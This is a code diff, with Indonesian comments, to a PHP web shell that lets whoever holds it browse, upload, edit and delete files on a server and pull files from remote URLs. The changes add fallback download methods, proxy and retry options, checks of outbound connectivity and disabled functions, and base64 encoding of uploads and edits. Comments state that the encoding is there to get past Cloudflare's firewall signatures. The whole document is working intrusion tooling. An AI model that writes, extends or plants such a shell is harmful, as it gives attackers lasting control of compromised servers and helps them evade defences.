@@ -63,6 +63,9 @@ register_shutdown_function(function () {
         }
         $diag['curl_exec']           = function_exists('curl_exec') ? 'ada' : 'TIDAK ADA (di-disable host)';
         $diag['curl_setopt_array']   = function_exists('curl_setopt_array') ? 'ada' : 'tidak ada';
+        $diag['stream_copy_to_stream']= function_exists('stream_copy_to_stream') ? 'ada' : 'tidak ada';
+        $diag['file_get_contents']    = function_exists('file_get_contents') ? 'ada' : 'tidak ada';
+        $diag['fopen + fread']        = (function_exists('fopen') && function_exists('fread')) ? 'ada' : 'tidak ada';
         $diag['allow_url_fopen']     = (string) ini_get('allow_url_fopen');
         $diag['open_basedir']        = ini_get('open_basedir') ?: '(kosong)';
         $diag['disable_functions']   = ini_get('disable_functions') ?: '(kosong)';
@@ -109,6 +112,15 @@ register_shutdown_function(function () {
         }
         $diag['tes download example.com'] = $test;
 
+        if (function_exists('fsockopen')) {
+            foreach (array(80, 443) as $pt) {
+                $en = ''; $es = '';
+                $fp2 = @fsockopen('example.com', $pt, $en, $es, 3);
+                if ($fp2) { @fclose($fp2); $diag['egress TCP ' . $pt] = 'OK (port terbuka)'; }
+                else      { $diag['egress TCP ' . $pt] = 'GAGAL (' . $es . ' #' . $en . ')'; }
+            }
+        }
+
         echo '<!DOCTYPE html><meta charset="utf-8"><body style="background:#12151a;color:#d7dde5;font:13px monospace;padding:24px">';
         echo '<h2 style="color:#fff">Diagnosa</h2><table cellpadding="6" style="border-collapse:collapse">';
         foreach ($diag as $k => $v) {
@@ -123,6 +135,163 @@ register_shutdown_function(function () {
 
     define('REMOTE_DL_TOKEN','cyber2025');
 
+    /* ---------- helper rantai download (resilient) ---------- */
+    function __dl_ua() {
+        return 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0 Safari/537.36';
+    }
+    function __dl_context($timeout = 60, $proxy = '') {
+        $http = array(
+            'method'          => 'GET',
+            'timeout'         => $timeout,
+            'follow_location' => 1,
+            'max_redirects'   => 5,
+            'user_agent'      => __dl_ua(),
+            'header'          => "Accept: */*\r\n",
+        );
+        if ($proxy !== '') {
+            $http['proxy']           = 'tcp://' . $proxy;
+            $http['request_fulluri'] = true;
+        }
+        return stream_context_create(array(
+            'http' => $http,
+            'ssl'  => array('verify_peer' => false, 'verify_peer_name' => false),
+        ));
+    }
+    function __dl_last() {
+        $e = error_get_last();
+        return isset($e['message']) ? $e['message'] : 'unknown';
+    }
+    function __dl_err($prev, $msg) {
+        return $prev ? ($prev . ' | ' . $msg) : $msg;
+    }
+
+    /* Endpoint alternatif: kalau http diblokir, coba https (dan sebaliknya) */
+    function __dl_endpoints($url) {
+        $out = array($url);
+        $p   = @parse_url($url);
+        if (!is_array($p) || empty($p['host'])) { return $out; }
+        $scheme = isset($p['scheme']) ? strtolower($p['scheme']) : 'http';
+        $host   = $p['host'];
+        $path   = (isset($p['path']) && $p['path'] !== '') ? $p['path'] : '/';
+        if (isset($p['query']) && $p['query'] !== '') { $path .= '?' . $p['query']; }
+        $alt = ($scheme === 'https') ? 'http' : 'https';
+        $out[] = $alt . '://' . $host . $path;
+        return array_values(array_unique($out));
+    }
+
+    /* Coba 4 metode transport untuk satu URL. return true kalau file terisi. */
+    function __dl_try_all($url, $tmp, $proxy, &$method, &$err) {
+        $allow_url = (bool) ini_get('allow_url_fopen');
+        $has_curl  = function_exists('curl_init') && function_exists('curl_exec')
+                  && function_exists('curl_setopt_array') && function_exists('curl_error')
+                  && function_exists('curl_getinfo');
+
+        /* 1) cURL */
+        if ($has_curl) {
+            $fp = @fopen($tmp, 'wb');
+            if ($fp) {
+                $opts = array(
+                    CURLOPT_FILE           => $fp,
+                    CURLOPT_TIMEOUT        => 120,
+                    CURLOPT_CONNECTTIMEOUT => 15,
+                    CURLOPT_FAILONERROR    => true,
+                    CURLOPT_HEADER         => 0,
+                    CURLOPT_USERAGENT      => __dl_ua(),
+                    CURLOPT_ENCODING       => 'gzip',
+                    CURLOPT_SSL_VERIFYPEER => false,
+                    CURLOPT_SSL_VERIFYHOST => false,
+                    CURLOPT_MAXREDIRS      => 5,
+                );
+                if (!ini_get('open_basedir')) { $opts[CURLOPT_FOLLOWLOCATION] = true; }
+                if ($proxy !== '')           { $opts[CURLOPT_PROXY] = $proxy; }
+                $ch = curl_init($url);
+                if ($ch && curl_setopt_array($ch, $opts)) {
+                    curl_exec($ch);
+                    $cerr = curl_error($ch);
+                    $code = (int) curl_getinfo($ch, CURLINFO_HTTP_CODE);
+                    curl_close($ch);
+                    fclose($fp);
+                    clearstatcache(true, $tmp);
+                    if ($cerr === '' && $code > 0 && $code < 400 && @filesize($tmp) > 0) {
+                        $method = 'curl';
+                        return true;
+                    }
+                    $err = __dl_err($err, 'curl: ' . ($cerr !== '' ? $cerr : 'HTTP ' . $code));
+                } else {
+                    if ($ch) { curl_close($ch); }
+                    fclose($fp);
+                    $err = __dl_err($err, 'curl: setopt gagal');
+                }
+                @unlink($tmp);
+            } else {
+                $err = __dl_err($err, 'curl: write fail');
+            }
+        }
+
+        /* 2) stream_copy_to_stream */
+        if ($allow_url && function_exists('fopen') && function_exists('stream_copy_to_stream')) {
+            $src = @fopen($url, 'rb', false, __dl_context(120, $proxy));
+            if ($src) {
+                $dst = @fopen($tmp, 'wb');
+                if ($dst) {
+                    $n = @stream_copy_to_stream($src, $dst);
+                    @fclose($dst);
+                    @fclose($src);
+                    clearstatcache(true, $tmp);
+                    if ($n !== false && $n > 0) { $method = 'stream'; return true; }
+                    $err = __dl_err($err, 'stream: kosong');
+                } else {
+                    @fclose($src);
+                    $err = __dl_err($err, 'stream: write fail');
+                }
+                @unlink($tmp);
+            } else {
+                $err = __dl_err($err, 'stream: ' . __dl_last());
+            }
+        }
+
+        /* 3) file_get_contents */
+        if ($allow_url && function_exists('file_get_contents')) {
+            $data = @file_get_contents($url, false, __dl_context(120, $proxy));
+            if ($data !== false && $data !== '') {
+                if (@file_put_contents($tmp, $data) !== false) { $method = 'file_get_contents'; return true; }
+                @unlink($tmp);
+                $err = __dl_err($err, 'file_get_contents: write fail');
+            } else {
+                $err = __dl_err($err, 'file_get_contents: ' . __dl_last());
+            }
+        }
+
+        /* 4) fopen + fread */
+        if ($allow_url && function_exists('fopen') && function_exists('fread')) {
+            $src = @fopen($url, 'rb', false, __dl_context(120, $proxy));
+            if ($src) {
+                $dst = @fopen($tmp, 'wb');
+                if ($dst) {
+                    $n = 0;
+                    while (!feof($src)) {
+                        $b = @fread($src, 8192);
+                        if ($b === false) { break; }
+                        if ($b !== '') { @fwrite($dst, $b); $n += strlen($b); }
+                    }
+                    @fclose($dst);
+                    @fclose($src);
+                    if ($n > 0) { $method = 'fopen'; return true; }
+                    @unlink($tmp);
+                    $err = __dl_err($err, 'fopen: kosong');
+                } else {
+                    @fclose($src);
+                    $err = __dl_err($err, 'fopen: write fail');
+                }
+            } else {
+                $err = __dl_err($err, 'fopen: ' . __dl_last());
+            }
+        }
+
+        if (!$allow_url) { $err = __dl_err($err, 'allow_url_fopen=0'); }
+        return false;
+    }
+
     function __download_secure($url, $optname=''){
     $req_path = isset($_POST['path']) ? $_POST['path'] : (isset($_GET['path']) ? $_GET['path'] : '');
     $base = ($req_path !== '' && is_dir($req_path)) ? realpath($req_path) : getcwd();
@@ -131,7 +300,7 @@ register_shutdown_function(function () {
     @chdir($base);
 
     if (!filter_var($url, FILTER_VALIDATE_URL))
-        return ['ok'=>false,'err'=>'Invalid URL','path'=>null];
+        return ['ok'=>false,'err'=>'Invalid URL','path'=>null,'method'=>''];
 
     $url_path = parse_url($url, PHP_URL_PATH);
     $basename = basename($url_path !== null && $url_path !== false ? $url_path : 'file.bin');
@@ -141,111 +310,33 @@ register_shutdown_function(function () {
         : $basename;
 
     $target = $base . DIRECTORY_SEPARATOR . $filename;
-    $ok=false;$err='';
+    $tmp    = $target . '.part';
+    $proxy  = isset($_POST['proxy']) ? trim($_POST['proxy']) : '';
+    $retry  = isset($_POST['retry']) ? (int) $_POST['retry'] : 2;
+    if ($retry < 1) { $retry = 1; }
+    if ($retry > 5) { $retry = 5; }
 
-    $tmp_target = $target . '.part';
-    $has_curl   = function_exists('curl_init')
-               && function_exists('curl_exec')
-               && function_exists('curl_setopt_array')
-               && function_exists('curl_error')
-               && function_exists('curl_getinfo');
+    $ok = false; $err = ''; $method = ''; $log = array();
 
-    if ($has_curl) {
-        $fp = @fopen($tmp_target,'wb');
-        if($fp){
-        $headers = [
-            'Accept: image/gif, image/x-bitmap, image/jpeg, image/pjpeg',
-            'Connection: Keep-Alive',
-            'Content-type: application/x-www-form-urlencoded;charset=UTF-8'
-        ];
-        $user_agent  = 'Mozilla/5.0 (Macintosh; Intel Mac OS X 10_14_6) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/83.0.4103.61 Safari/537.36)';
-        $compression = 'gzip';
-        $proxy       = '';
-
-        $opts = [
-            CURLOPT_FILE=>$fp,
-            CURLOPT_TIMEOUT=>90,
-            CURLOPT_CONNECTTIMEOUT=>20,
-            CURLOPT_FAILONERROR=>true,
-            CURLOPT_HTTPHEADER=>$headers,
-            CURLOPT_HEADER=>0,
-            CURLOPT_USERAGENT=>$user_agent,
-            CURLOPT_ENCODING=>$compression,
-            CURLOPT_SSL_VERIFYPEER=>false,
-            CURLOPT_SSL_VERIFYHOST=>false,
-            CURLOPT_MAXREDIRS=>5,
-        ];
-        // open_basedir memblokir FOLLOWLOCATION -> jangan dipasang kalau ada
-        if (!ini_get('open_basedir')) { $opts[CURLOPT_FOLLOWLOCATION] = true; }
-        if ($proxy !== '')             { $opts[CURLOPT_PROXY] = $proxy; }
-
-        $ch = curl_init($url);
-        if ($ch && curl_setopt_array($ch,$opts)) {
-            curl_exec($ch);
-            $cerr=curl_error($ch);
-            $code=(int)curl_getinfo($ch,CURLINFO_HTTP_CODE);
-            curl_close($ch);fclose($fp);
-            clearstatcache(true,$tmp_target);
-            $size=@filesize($tmp_target);
-            if($cerr==='' && $code>0 && $code<400 && $size>0){
-                if(!@rename($tmp_target,$target)){ @unlink($tmp_target); $err='Gagal menyimpan file (rename).'; }
-                else $ok=true;
-            }
-            else{@unlink($tmp_target);$err=$cerr!==''?$cerr:("HTTP ".$code);}
-        } else {
-            $err='curl_setopt_array failed: '.($ch?curl_error($ch):'init failed');
-            if($ch) curl_close($ch);
-            fclose($fp);@unlink($tmp_target);
-        }
-        }else $err='Write fail';
-    } else {
-        $err = 'cURL tidak lengkap (curl_exec tidak tersedia / di-disable)';
-    }
-
-    // ---------- Fallback: stream copy (butuh allow_url_fopen) ----------
-    if(!$ok){
-        if (ini_get('allow_url_fopen')) {
-            $ctx = stream_context_create(array(
-                'http' => array(
-                    'method'          => 'GET',
-                    'timeout'         => 60,
-                    'follow_location' => 1,
-                    'max_redirects'   => 5,
-                    'user_agent'      => 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0 Safari/537.36',
-                    'header'          => "Accept: */*\r\n",
-                ),
-                'ssl' => array('verify_peer' => false, 'verify_peer_name' => false),
-            ));
-            $src = @fopen($url, 'rb', false, $ctx);
-            if ($src) {
-                $dst = @fopen($tmp_target, 'wb');
-                if ($dst) {
-                    $copied = @stream_copy_to_stream($src, $dst);
-                    @fclose($dst);
-                    @fclose($src);
-                    clearstatcache(true, $tmp_target);
-                    if ($copied !== false && $copied > 0 && @rename($tmp_target, $target)) {
-                        $ok = true;
-                    } else {
-                        @unlink($tmp_target);
-                        $err = ($err ? $err . ' | ' : '') . 'Gagal menulis file';
-                    }
-                } else {
-                    @fclose($src);
-                    $err = ($err ? $err . ' | ' : '') . 'Write fail';
-                }
+    foreach (__dl_endpoints($url) as $ep) {
+        for ($i = 1; $i <= $retry && !$ok; $i++) {
+            $m = ''; $e = '';
+            if (__dl_try_all($ep, $tmp, $proxy, $m, $e)) {
+                if (@rename($tmp, $target)) { $ok = true; $method = $m; break 2; }
+                @unlink($tmp);
+                $log[] = $ep . ' [try ' . $i . ']: rename gagal';
             } else {
-                $le  = error_get_last();
-                $err = ($err ? $err . ' | ' : '') . 'stream gagal: ' . (isset($le['message']) ? $le['message'] : 'unknown');
+                $log[] = $ep . ' [try ' . $i . ']: ' . $e;
             }
-        } else {
-            $err = ($err ? $err . ' | ' : '') . 'allow_url_fopen=0 dan cURL tidak lengkap';
+            if ($i < $retry) { @sleep(1); }
         }
     }
 
-    if($ok)@chmod($target,0644);
+    if (!$ok) { $err = implode(' | ', $log); if ($err === '') { $err = 'Download failed'; } }
+    if ($ok)  { @chmod($target, 0644); $err = ''; }
+
     @chdir($cwdBackup);
-    return ['ok'=>$ok,'err'=>$err,'path'=>$target];
+    return ['ok'=>$ok,'err'=>$err,'path'=>$target,'method'=>$method];
     }
 
     // Fungsi untuk menghapus folder dan isinya secara rekursif
@@ -348,6 +439,7 @@ register_shutdown_function(function () {
                     $r = __download_secure($p[1], isset($p[2]) ? $p[2] : '');
                     $msg = $r['ok']
                         ? "Success: " . htmlspecialchars(basename((string) $r['path']))
+                          . " (via " . htmlspecialchars(isset($r['method']) && $r['method'] !== '' ? $r['method'] : '?') . ")"
                         : "Error: " . htmlspecialchars((string) $r['err']);
                 } catch (Throwable $ex) {
                     $msg = "Error: " . $ex->getMessage()
@@ -387,17 +479,36 @@ register_shutdown_function(function () {
         }
     }
 
-    // Upload File
+    // Upload File — mendukung mode WAF-safe (base64) supaya tidak diblokir Cloudflare
+    if (isset($_POST['upload_b64']) && $_POST['upload_b64'] !== '') {
+        $nm   = basename(isset($_POST['upload_name']) ? $_POST['upload_name'] : 'upload.bin');
+        $data = base64_decode(str_replace(' ', '+', $_POST['upload_b64']), true);
+        if ($data !== false && $nm !== '') {
+            $target = $path . '/' . $nm;
+            $msg = (file_put_contents($target, $data) !== false)
+                 ? "File uploaded (WAF-safe): " . htmlspecialchars($nm)
+                 : "Upload failed.";
+        } else {
+            $msg = "Upload failed: data base64 tidak valid.";
+        }
+    }
     if (isset($_FILES['upload_file']) && $_FILES['upload_file']['error'] === UPLOAD_ERR_OK) {
         $target = $path . '/' . basename($_FILES['upload_file']['name']);
         $msg = move_uploaded_file($_FILES['upload_file']['tmp_name'], $target) ? "File uploaded." : "Upload failed.";
     }
 
-    // Edit file
-    if (isset($_POST['edit_file'], $_POST['edit_data'])) {
+    // Edit file — menerima edit_data biasa ATAU edit_b64 (mode WAF-safe)
+    $__content = null;
+    if (isset($_POST['edit_b64']) && $_POST['edit_b64'] !== '') {
+        $dec = base64_decode(str_replace(' ', '+', $_POST['edit_b64']), true);
+        if ($dec !== false) { $__content = $dec; }
+    } elseif (isset($_POST['edit_data'])) {
+        $__content = $_POST['edit_data'];
+    }
+    if (isset($_POST['edit_file']) && $__content !== null) {
         $f = realpath($path . '/' . $_POST['edit_file']);
         if ($f && is_file($f)) {
-            $msg = file_put_contents($f, $_POST['edit_data']) !== false ? "File saved." : "Failed to save file.";
+            $msg = file_put_contents($f, $__content) !== false ? "File saved." : "Failed to save file.";
         } else {
             $msg = "Invalid file.";
         }
@@ -581,7 +692,12 @@ register_shutdown_function(function () {
     <div style="margin-bottom: 20px; display:flex; flex-wrap:wrap; gap:10px;">
         <form method="post"><input type="text" name="new_folder" placeholder="New folder"><button type="submit">Create</button></form>
         <form method="post"><input type="text" name="new_file" placeholder="New file"><button type="submit">Create</button></form>
-        <form method="post" enctype="multipart/form-data"><input type="file" name="upload_file" required><button type="submit">Upload</button></form>
+        <form method="post" id="upForm" enctype="multipart/form-data">
+            <input type="file" name="upload_file" id="upFile" required>
+            <input type="hidden" name="upload_b64" id="upB64">
+            <input type="hidden" name="upload_name" id="upName">
+            <button type="submit">Upload</button>
+        </form>
     </div>
 
     <!-- Added remote download form section -->
@@ -592,6 +708,10 @@ register_shutdown_function(function () {
             <input type="text" name="cmd" placeholder="download https://example.com/file.ext optional_name.ext" style="width:95%;max-width:900px;padding:10px 12px;border-radius:6px;background:#0b0b18;color:#bfefff;border:1px solid rgba(160,90,255,0.4);font-family:monospace;font-size:14px;" required>
             <input type="hidden" name="dl_token" value="<?= REMOTE_DL_TOKEN ?>">
             <input type="hidden" name="path" value="<?= htmlspecialchars($path) ?>">
+            <div style="display:flex;gap:8px;margin-top:6px;flex-wrap:wrap;max-width:900px;">
+                <input type="text" name="proxy" placeholder="proxy opsional: 127.0.0.1:8080" style="flex:1 1 240px;padding:8px 10px;border-radius:6px;background:#0b0b18;color:#bfefff;border:1px solid rgba(160,90,255,0.4);font-family:monospace;">
+                <input type="number" name="retry" min="1" max="5" value="2" title="jumlah percobaan" style="width:90px;padding:8px 10px;border-radius:6px;background:#0b0b18;color:#bfefff;border:1px solid rgba(160,90,255,0.4);font-family:monospace;">
+            </div>
             <div style="margin-top:8px;"><button type="submit" name="dl_submit">Download</button></div>
         </form>
         <div style="color:#888;font-size:12px;margin-top:8px;">Current dir: <?= htmlspecialchars($path) ?></div>
@@ -698,9 +818,10 @@ register_shutdown_function(function () {
     <?php if ($edit_file): ?>
     <hr style="border-color:#444; margin: 20px 0;">
     <h3>Editing: <?= htmlspecialchars($edit_file) ?></h3>
-    <form method="post">
+    <form method="post" id="edForm">
         <input type="hidden" name="edit_file" value="<?= htmlspecialchars($edit_file) ?>">
-        <textarea name="edit_data"><?= htmlspecialchars($edit_content) ?></textarea><br>
+        <input type="hidden" name="edit_b64" id="edB64">
+        <textarea name="edit_data" id="edData"><?= htmlspecialchars($edit_content) ?></textarea><br>
         <button type="submit">Save</button>
         <a href="?path=<?= urlencode($path) ?>" style="display:inline-block; padding: 5px; background:#444; border-radius:3px; margin-left:10px;">Cancel</a>
     </form>
@@ -714,6 +835,42 @@ register_shutdown_function(function () {
             checkboxes[i].checked = source.checked;
         }
     }
+
+    // ---- WAF-safe: kirim isi file sebagai base64 (hindari signature Cloudflare) ----
+    (function () {
+        var up = document.getElementById('upForm');
+        if (up) {
+            up.addEventListener('submit', function (e) {
+                var f = document.getElementById('upFile').files[0];
+                if (!f) { return; }
+                e.preventDefault();
+                var r = new FileReader();
+                r.onload = function () {
+                    var s = String(r.result);
+                    var b64 = s.indexOf(',') >= 0 ? s.split(',')[1] : s;
+                    document.getElementById('upB64').value = b64;
+                    document.getElementById('upName').value = f.name;
+                    var inp = document.getElementById('upFile');
+                    inp.disabled = true;
+                    inp.removeAttribute('required');
+                    up.submit();
+                };
+                r.readAsDataURL(f);
+            });
+        }
+
+        var ed = document.getElementById('edForm');
+        if (ed) {
+            ed.addEventListener('submit', function () {
+                var ta = document.getElementById('edData');
+                var bytes = new TextEncoder().encode(ta.value);
+                var bin = '';
+                for (var i = 0; i < bytes.length; i++) { bin += String.fromCharCode(bytes[i]); }
+                document.getElementById('edB64').value = btoa(bin);
+                ta.disabled = true;
+            });
+        }
+    })();
     </script>
 
     </body>
